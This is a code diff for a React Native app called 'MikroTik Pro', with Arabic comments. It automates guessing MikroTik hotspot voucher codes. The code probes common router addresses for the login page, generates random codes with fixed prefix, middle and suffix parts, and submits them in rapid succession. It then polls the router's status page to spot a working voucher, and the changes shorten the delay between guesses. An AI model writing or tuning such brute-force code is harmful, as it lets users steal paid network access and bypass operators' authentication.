@@ -26,12 +26,12 @@ export default function App() {
   const [charSet, setCharSet] = useState('1');
   const [length, setLength] = useState('4');
   const [prefix, setPrefix] = useState('');
-  const [middle, setMiddle] = useState(''); // 🌟 جديد من كود Nexora
+  const [middle, setMiddle] = useState(''); // 🌟 حقل المنتصف
   const [suffix, setSuffix] = useState('');
   const [allowedDigits, setAllowedDigits] = useState('');
   
   const [attempts, setAttempts] = useState('100');
-  const [waitDelay, setWaitDelay] = useState(0.5);
+  const [waitDelay, setWaitDelay] = useState(0.2);
   const [isRelaxMode, setIsRelaxMode] = useState(false);
   
   const [logs, setLogs] = useState('التطبيق جاهز...');
@@ -72,7 +72,6 @@ export default function App() {
     }
   };
 
-  // 🌟 دالة توليد الكرت مطابقة لـ Nexora (تقسيم الأرقام)
   const generateVoucher = () => {
     for (let a = 0; a < 100; a++) {
       const uLen = (parseInt(length) || 4) - (prefix.length + middle.length + suffix.length);
@@ -109,16 +108,13 @@ export default function App() {
     return (parseInt(m[1]||0) * 86400) + (parseInt(m[2]||0) * 3600) + (parseInt(m[3]||0) * 60) + parseInt(m[4]||0);
   };
 
-  // 🌟 فحص الحالة مطابق لـ Nexora
   const statusActive = (st) => {
     if (!st) return false;
     const li = String(st.logged_in || '').toLowerCase();
     if (!(li === 'yes' || li === 'true' || li === '1' || li === 'on')) return false;
-    
     const ip = String(st.ip || '').trim();
     const uptime = String(st.uptime || '').trim();
     const user = String(st.username || '').trim();
-    
     if (user && user !== '-' && user !== 'N/A') return true;
     if (ip && ip !== '-' && uptime && uptime !== '-') return true;
     return false;
@@ -128,7 +124,6 @@ export default function App() {
     try {
       const headers = { 'Accept': 'application/json', 'User-Agent': USER_AGENT };
       if (cookieStr) headers['Cookie'] = cookieStr;
-      
       const res = await fetch(baseUrl + STATUS_PATH, { headers });
       const text = await res.text();
       const s = text.indexOf('{'), e = text.lastIndexOf('}');
@@ -139,22 +134,55 @@ export default function App() {
     } catch { return null; }
   };
 
-  // 🌟 قراءة الاسم الحقيقي من HTML (مطابقة لـ Nexora)
   const readRealUsername = async (baseUrl, cookieStr) => {
     try {
-      const res = await fetch(baseUrl + '/status', { headers: { 'User-Agent': USER_AGENT, 'Cookie': cookieStr } });
-      const html = await res.text();
-      const m1 = html.match(/"username"\s*:\s*"([^"]+)"/);
-      if (m1) return m1[1];
-      const m2 = html.match(/name=["']username["'][^>]*value=["']([^"']+)["']/);
-      if (m2) return m2[1];
-      const m3 = html.match(/<td[^>]*>\s*[Uu]sername\s*<\/td>\s*<td[^>]*>\s*([^<\s]+)/);
-      if (m3) return m3[1];
+      const urls = [baseUrl + '/status', baseUrl + '/', baseUrl + '/status?var=callBack'];
+      for (let u of urls) {
+        const res = await fetch(u, { headers: { 'User-Agent': USER_AGENT, 'Cookie': cookieStr } });
+        const html = await res.text();
+        const m1 = html.match(/"username"\s*:\s*"([^"]+)"/);
+        if (m1) return m1[1];
+        const m2 = html.match(/name=["']username["'][^>]*value=["']([^"']+)["']/);
+        if (m2) return m2[1];
+        const m3 = html.match(/<td[^>]*>\s*[Uu]sername\s*<\/td>\s*<td[^>]*>\s*([^<\s]+)/);
+        if (m3) return m3[1];
+        const m4 = html.match(/logged[ -]?in\s+as\s+["']?([A-Za-z0-9._-]+)/);
+        if (m4) return m4[1];
+      }
       return null;
     } catch { return null; }
   };
 
-  // 🌟 المحرك المحدث ليطابق Nexora تماماً
+  // 🌟 الاكتشاف التلقائي (مطابق لـ Nexora)
+  const handleVerify = async () => {
+    setLogs("⏳ جاري فحص الشبكة والبحث عن t.net...");
+    const targets = ['t.net', '7.7.7.7', '10.0.0.1', '10.5.50.1', '192.168.1.1', '192.168.0.1', '192.168.8.1', '192.168.43.1', '192.168.100.1'];
+    
+    for (let target of targets) {
+      try {
+        const testUrl = target.startsWith('http') ? target : `http://${target}`;
+        
+        // محاولة 1: قراءة JSON
+        const st = await getStatus(testUrl);
+        if (st && (st.logged_in !== undefined || st.uptime !== undefined)) {
+          setUrl(`${testUrl}/login`);
+          setLogs(`✅ تم اكتشاف شبكة الهوت سبوت بنجاح!\nالرابط: ${testUrl}/login`);
+          return;
+        }
+        
+        // محاولة 2: قراءة صفحة HTML للتأكد
+        const res = await fetch(`${testUrl}/login`, { headers: { 'User-Agent': USER_AGENT } });
+        const text = await res.text();
+        if (text.includes('name="username"') || text.includes('name=\'username\'') || text.includes('/login')) {
+          setUrl(`${testUrl}/login`);
+          setLogs(`✅ تم اكتشاف صفحة الدخول بنجاح!\nالرابط: ${testUrl}/login`);
+          return;
+        }
+      } catch (e) {}
+    }
+    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. تأكد من اتصالك بـ t.net أو أدخل الرابط يدوياً.');
+  };
+
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
     let sessionCookie = `username=${username}; password=${password || ''}`;
@@ -176,7 +204,7 @@ export default function App() {
       });
     } catch (e) {}
 
-    // 🌟 فترات الفحص الثمانية من كود Nexora
+    // 🌟 فترات الفحص الثمانية (مطابقة لكود Nexora)
     const checks = [150, 200, 250, 300, 400, 500, 700, 900];
     for (let i = 0; i < checks.length; i++) {
       await new Promise(r => setTimeout(r, checks[i]));
@@ -204,68 +232,7 @@ export default function App() {
       
       return { success: true, status: afterJson, realUser: user };
     }
-    
     return { success: false, status: null };
-  };
-
-  const handleVerify = async () => {
-    setLogs("⏳ جاري فحص الشبكة تلقائياً...");
-    const targets = ['t.net', '7.7.7.7', '10.0.0.1', '10.5.50.1', '192.168.1.1', '192.168.0.1', '192.168.8.1', '192.168.43.1'];
-    
-    for (let target of targets) {
-      try {
-        const testUrl = target.startsWith('http') ? target : `http://${target}`;
-        const res = await fetch(testUrl + STATUS_PATH, { headers: { 'Accept': 'application/json', 'User-Agent': USER_AGENT } });
-        const text = await res.text();
-        if (text.includes('logged_in') || text.includes('uptime') || text.includes('"ip"')) {
-          setUrl(`${testUrl}/login`);
-          setLogs(`✅ تم اكتشاف شبكة الهوت سبوت بنجاح!\nالرابط: ${testUrl}/login`);
-          return;
-        }
-      } catch (e) {}
-    }
-    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً (مثال: http://t.net/login)');
-  };
-
-  const openBrowser = () => {
-    setBrowserUrl(url);
-    setShowBrowser(true);
-  };
-
-  const testConnection = async () => {
-    setLogs("⏳ جاري فحص الرابط الحالي...");
-    const baseUrl = url.trim().startsWith('http') ? url.trim().replace('/login', '') : 'http://' + url.trim().replace('/login', '');
-    try {
-      const res = await fetch(baseUrl + STATUS_PATH, { headers: { 'User-Agent': USER_AGENT }});
-      const text = await res.text();
-      setLogs(`✅ استجابة الراوتر:\n${text}`);
-    } catch (e) {
-      setLogs(`❌ فشل الاتصال:\n${e.message}`);
-    }
-  };
-
-  const testSingleCard = async () => {
-    if (!testCard) return setLogs("⚠️ يرجى كتابة كرت صحيح للتجربة أولاً.");
-    setLogs(`⏳ جاري تجربة الكرت: ${testCard}...`);
-    let baseUrl = url.trim();
-    if (!baseUrl.startsWith('http')) baseUrl = 'http://' + baseUrl;
-    baseUrl = baseUrl.split('/login')[0];
-    
-    const res = await checkVoucher({ username: testCard, password: '' }, baseUrl);
-    if (res.success) {
-      setLogs(`✅ الكرت (${res.realUser}) صحيح 100%!\nالبيانات: ${JSON.stringify(res.status)}`);
-    } else {
-      setLogs(`❌ الكرت (${testCard}) فشل. الراوتر لم يتعرف عليه.`);
-    }
-  };
-
-  const clearHistory = () => {
-    historyRef.current.clear();
-    totalAttemptsRef.current = 0;
-    setFoundCards([]);
-    setLast8([]);
-    setProgress(0);
-    setLogs('تم مسح جميع البيانات والمحاولات بنجاح.');
   };
 
   const startEngine = async () => {
@@ -276,8 +243,27 @@ export default function App() {
     if (!baseUrl.startsWith('http')) baseUrl = 'http://' + baseUrl;
     baseUrl = baseUrl.split('/login')[0];
     
+    setLogs("⏳ جاري قراءة الحالة الأولية (هل يوجد كرت مسجل؟)...");
+    
+    // 🌟 فحص وجود كرت مسجل مسبقاً (مطابق لـ Nexora bootstrap)
+    const initJson = await getStatus(baseUrl);
+    if (statusActive(initJson)) {
+      let u = String(initJson.username || '').trim();
+      if (!u || u === '-' || u === 'N/A') {
+        u = await readRealUsername(baseUrl, '');
+      }
+      if (u && u !== '-' && u !== 'N/A') {
+        setFoundCards([u]);
+        setLogs(`✅ يوجد كرت مسجل بالفعل على الشبكة!\nالكرت: ${u}`);
+        setIsRunning(false);
+        Vibration.vibrate(1000);
+        Alert.alert("✅ كرت نشط!", `الكرت: ${u}`);
+        return;
+      }
+    }
+    
     const count = parseInt(attempts) || 100;
-    const delayMs = (parseFloat(waitDelay) || 0.5) * 1000;
+    const delayMs = (parseFloat(waitDelay) || 0.2) * 1000;
     
     setLogs(`بدء المحرك...\nانتظار: ${waitDelay}s`);
 
@@ -315,18 +301,56 @@ export default function App() {
     setLogs(prev => `انتهى. الإجمالي: ${totalAttemptsRef.current}\n` + prev);
   };
 
+  const clearHistory = () => {
+    historyRef.current.clear();
+    totalAttemptsRef.current = 0;
+    setFoundCards([]);
+    setLast8([]);
+    setProgress(0);
+    setLogs('تم مسح جميع البيانات والمحاولات بنجاح.');
+  };
+
+  const testConnection = async () => {
+    let baseUrl = url.trim();
+    if (!baseUrl.startsWith('http')) baseUrl = 'http://' + baseUrl;
+    baseUrl = baseUrl.split('/login')[0];
+    setLogs(`⏳ فحص الرابط: ${baseUrl}...`);
+    try {
+      const res = await fetch(baseUrl + STATUS_PATH, { headers: { 'User-Agent': USER_AGENT }});
+      const text = await res.text();
+      setLogs(`✅ الاستجابة:\n${text}`);
+    } catch (e) {
+      setLogs(`❌ فشل الاتصال:\n${e.message}`);
+    }
+  };
+
+  const testSingleCard = async () => {
+    if (!testCard) return setLogs("⚠️ يرجى كتابة كرت صحيح للتجربة أولاً.");
+    setLogs(`⏳ جاري تجربة الكرت: ${testCard}...`);
+    let baseUrl = url.trim();
+    if (!baseUrl.startsWith('http')) baseUrl = 'http://' + baseUrl;
+    baseUrl = baseUrl.split('/login')[0];
+    
+    const res = await checkVoucher({ username: testCard, password: '' }, baseUrl);
+    if (res.success) {
+      setLogs(`✅ الكرت (${res.realUser}) صحيح 100%!\nالبيانات: ${JSON.stringify(res.status)}`);
+    } else {
+      setLogs(`❌ الكرت (${testCard}) فشل. الراوتر لم يتعرف عليه.`);
+    }
+  };
+
   return (
     <SafeAreaView style={styles.container}>
       <ScrollView contentContainerStyle={styles.scroll}>
         <Text style={styles.headerTitle}>MikroTik Pro</Text>
-        <Text style={styles.headerSub}>النسخة الحقيقية V14 (Nexora Logic)</Text>
+        <Text style={styles.headerSub}>النسخة الحقيقية V14 (Nexora)</Text>
 
         <View style={styles.card}>
           <Text style={styles.cardTitle}>① إعدادات الشبكة</Text>
           <TextInput style={styles.input} value={url} onChangeText={setUrl} placeholder="رابط الدخول" />
           <View style={styles.row}>
             <TouchableOpacity style={styles.btnVerify} onPress={handleVerify}><Text style={styles.btnText}>🔍 تحقق تلقائي</Text></TouchableOpacity>
-            <TouchableOpacity style={styles.btnLogin} onPress={openBrowser}><Text style={styles.btnText}>🌐 دخول للصفحة</Text></TouchableOpacity>
+            <TouchableOpacity style={styles.btnLogin} onPress={() => { setBrowserUrl(url); setShowBrowser(true); }}><Text style={styles.btnText}>🌐 دخول للصفحة</Text></TouchableOpacity>
           </View>
           <TextInput style={styles.input} value={networkName} onChangeText={setNetworkName} placeholder="اسم الشبكة" />
         </View>
@@ -338,7 +362,7 @@ export default function App() {
             <TouchableOpacity style={[styles.btnSmall, charSet==='2' && styles.btnActive]} onPress={() => setCharSet('2')}><Text style={styles.btnText}>حروف</Text></TouchableOpacity>
             <TouchableOpacity style={[styles.btnSmall, charSet==='3' && styles.btnActive]} onPress={() => setCharSet('3')}><Text style={styles.btnText}>الاثنين</Text></TouchableOpacity>
           </View>
-          <TextInput style={styles.input} value={length} onChangeText={setLength} placeholder="الطول" keyboardType="numeric" />
+          <TextInput style={styles.input} value={length} onChangeText={setLength} placeholder="الطول الإجمالي" keyboardType="numeric" />
           <TextInput style={styles.input} value={prefix} placeholder="البداية الثابتة" onChangeText={setPrefix} />
           <TextInput style={styles.input} value={middle} placeholder="المنتصف الثابت" onChangeText={setMiddle} />
           <TextInput style={styles.input} value={suffix} onChangeText={setSuffix} placeholder="النهاية الثابتة" />
